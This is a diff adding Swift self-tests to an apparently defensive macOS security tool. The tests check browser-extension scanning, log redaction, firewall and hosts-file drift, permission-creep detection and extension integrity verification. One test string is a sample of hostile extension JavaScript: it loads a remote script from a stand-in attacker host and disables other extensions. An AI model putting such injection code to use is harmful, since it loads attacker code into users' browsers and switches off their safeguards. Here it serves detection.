@@ -845,6 +845,84 @@ enum SelfTest {
               "Chromium unpacked extension with cookies + raw-IP exfil + eval(atob) flagged High with T1539 & T1176")
         check(BrowserExtensionAudit.scanScriptSource("console.log('clean extension');").isEmpty,
               "clean extension JS produces zero static risk hits")
+        check(BrowserExtensionAudit.scanScriptSource(#"const s = document.createElement('script'); s.src = 'https://evil.example/a.js'; chrome.management.setEnabled(id, false);"#).count >= 2,
+              "expanded static JS scanner catches remote script injection and disabling other extensions")
+
+        print("SQLite state store, error logging, extension drift & app launch item discovery")
+        let dbURL = dir.appending(path: "test-state.sqlite")
+        let testStore = StateStore(url: dbURL)
+        AppLog.error("Apps", "Failed to remove TeamViewer with Bearer secret_token_xyz123", context: "/Applications/TeamViewer.app", store: testStore)
+        let loggedErrors = testStore.recentErrors(limit: 10)
+        check(loggedErrors.count == 1 && loggedErrors[0].subsystem == "Apps" && !loggedErrors[0].message.contains("secret_token_xyz123"),
+              "AppLog records redacted errors to local SQLite store")
+        let exportedDiag = AppLog.exportDiagnostics(store: testStore)
+        check(exportedDiag.contains("BigMac Diagnostic Report") && exportedDiag.contains("TeamViewer") && !exportedDiag.contains("secret_token_xyz123"),
+              "AppLog.exportDiagnostics produces a redacted bug report")
+
+        testStore.setBlockState(key: "pf.blocked_ips", value: #"["203.0.113.9"]"#)
+        testStore.setBlockState(key: "pf.scrub_enabled", value: "1")
+        testStore.setBlockState(key: "hosts.installed", value: "1")
+        testStore.setBlockState(key: "hosts.fingerprint", value: "abc123")
+        let driftedPosture = TrafficFilter.FirewallPosture(firewallEnabled: true, stealthMode: true, blockAllIncoming: false, pfEnabled: true, blockedIPs: [], scrubEnabled: false)
+        let netDrifts = testStore.validateNetworkPosture(driftedPosture)
+        check(netDrifts.count == 2 && netDrifts.contains { $0.kind == "pf.blocked_ips" } && netDrifts.contains { $0.kind == "pf.scrub_enabled" },
+              "StateStore detects pf IP blocklist and scrub drift against saved baseline")
+        let hostsDrift = testStore.validateHostsStatus(HostsBlocker.Status(installed: false, entries: 0, fingerprint: nil, malformed: false))
+        check(hostsDrift?.kind == "hosts.installed", "StateStore detects externally stripped /etc/hosts blocklist")
+
+        // Audit run history & extension permission-creep drift
+        let sampleAuditItem = AuditItem(id: "audit:test:1", kind: .persistence, title: "test.agent", evidence: ["runs: /tmp/a"], signals: ["unsigned"], severity: .medium)
+        testStore.recordAuditRun(observations: [sampleAuditItem], notes: [], severityFor: { $0.severity })
+        let prevHashes = testStore.latestAuditFindingHashes()
+        check(prevHashes["audit:test:1"] == StateStore.contentHash(for: sampleAuditItem) && testStore.recentAuditRuns().count == 1,
+              "StateStore persists audit runs and finding content hashes across restarts")
+
+        let extV1 = BrowserExtensionAudit.ExtensionRecord(
+            id: "browser:Chrome:Default:testext", extID: "testext", browser: "Chrome", browserBundleID: "com.google.Chrome",
+            profile: "Default", name: "Helper", version: "1.0", manifestVersion: 3, enabled: true, installSource: .webStore,
+            updateURL: "https://clients2.google.com/service/update2/crx", path: nil,
+            permissions: ["storage"], hostPermissions: ["https://example.com/*"],
+            issues: [], risk: .none, drift: [], contentHash: "h1", codeIdentity: nil
+        )
+        _ = BrowserExtensionAudit.applyDriftAnalysis([extV1], store: testStore, recordSnapshots: true)
+        let extV2 = BrowserExtensionAudit.ExtensionRecord(
+            id: "browser:Chrome:Default:testext", extID: "testext", browser: "Chrome", browserBundleID: "com.google.Chrome",
+            profile: "Default", name: "Helper", version: "1.1", manifestVersion: 3, enabled: true, installSource: .webStore,
+            updateURL: "https://clients2.google.com/service/update2/crx", path: nil,
+            permissions: ["storage", "cookies"], hostPermissions: ["<all_urls>"],
+            issues: [], risk: .none, drift: [], contentHash: "h2", codeIdentity: nil
+        )
+        let driftedExts = BrowserExtensionAudit.applyDriftAnalysis([extV2], store: testStore, recordSnapshots: true)
+        check(driftedExts.count == 1
+              && driftedExts[0].risk == .high
+              && driftedExts[0].drift.contains { $0.contains("Updated v1.0") }
+              && driftedExts[0].issues.contains { $0.code == "drift.permission_creep" }
+              && driftedExts[0].issues.contains { $0.code == "drift.host_creep" }
+              && testStore.extensionHistory(browser: "Chrome", profile: "Default", extID: "testext").count == 2,
+              "Extension drift analysis catches version updates, critical permission creep, and host expansion via SQLite history")
+
+        let fakeLaunchDir = fakeHome.appending(path: "Library/LaunchAgents")
+        try! fm.createDirectory(at: fakeLaunchDir, withIntermediateDirectories: true)
+        let tvAgent = fakeLaunchDir.appending(path: "com.teamviewer.desktop.plist")
+        try! Data().write(to: tvAgent)
+        let discoveredLaunch = AppScanner.relatedLaunchItems(bundleID: "com.teamviewer.TeamViewer", home: fakeHome, includeSystem: false)
+        check(discoveredLaunch.contains { FS.key($0) == FS.key(tvAgent) }, "AppScanner.relatedLaunchItems matches vendor LaunchAgents by bundle ID prefix")
+
+        // First-party BigMac browser extension verification (passes only on exact ID or SHA-256-verified unpacked folder)
+        let fpBase = dir.appending(path: "fp-ext-test")
+        let fpFolder = fpBase.appending(path: "BrowserExtension")
+        try! fm.createDirectory(at: fpFolder, withIntermediateDirectories: true)
+        let fpManifest = Data(#"{"manifest_version":3,"name":"BigMac Fixture Blocker","version":"1.0"}"#.utf8)
+        try! fpManifest.write(to: fpFolder.appending(path: "manifest.json"))
+        let fpHash = SHA256.hash(data: fpManifest).map { String(format: "%02x", $0) }.joined()
+        try! Data("\(fpHash)  manifest.json\n".utf8).write(to: fpBase.appending(path: "BrowserExtension.sha256"))
+        check(BrowserExtensionAudit.isFirstPartyBigMacExtension(extID: "fixture@bigmac.example", path: nil, storeID: nil, firefoxID: "fixture@bigmac.example", stableFolder: fpFolder)
+              && BrowserExtensionAudit.isFirstPartyBigMacExtension(extID: "aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa", path: nil, storeID: "aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa", firefoxID: nil, stableFolder: fpFolder)
+              && BrowserExtensionAudit.isFirstPartyBigMacExtension(extID: "unpackedid", path: fpFolder, storeID: nil, firefoxID: nil, stableFolder: fpFolder),
+              "BrowserExtensionAudit recognizes verified first-party BigMac extension (AMO ID, Store ID, and SHA-256-verified unpacked folder)")
+        try! Data(#"{"manifest_version":3,"name":"Tampered","version":"1.0"}"#.utf8).write(to: fpFolder.appending(path: "manifest.json"))
+        check(!BrowserExtensionAudit.isFirstPartyBigMacExtension(extID: "unpackedid", path: fpFolder, storeID: nil, firefoxID: nil, stableFolder: fpFolder),
+              "BrowserExtensionAudit rejects tampered files inside BigMac's unpacked extension folder")
 
         // 2. Firefox extensions.json (unsigned temporary add-on with broad hosts + cookies)
         let ffProfile = fakeHome.appending(path: "Library/Application Support/Firefox/Profiles/test.default")
